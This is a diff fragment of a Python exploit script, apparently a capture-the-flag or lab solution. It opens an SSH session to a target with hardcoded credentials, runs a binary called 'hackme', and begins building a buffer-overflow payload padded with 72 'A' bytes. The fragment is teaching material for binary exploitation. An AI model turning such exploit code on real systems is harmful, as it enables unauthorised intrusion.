@@ -10,9 +10,9 @@ if len(sys.argv) != 2:
 target = sys.argv[1]
 
 # Establishing ssh session
-ssh_session = ssh('USERNAME',target,password='PASSWORD')
-info("Opening ./hacktheworld")
-proc = ssh_session.process('./hacktheworld')
+ssh_session = ssh('meeran',target,password='averylongsecurepassword')
+info("Opening ./hackme")
+proc = ssh_session.process('./hackme')
 
 # Preparing the payload
 junk = b"A"*72 # Just some junk
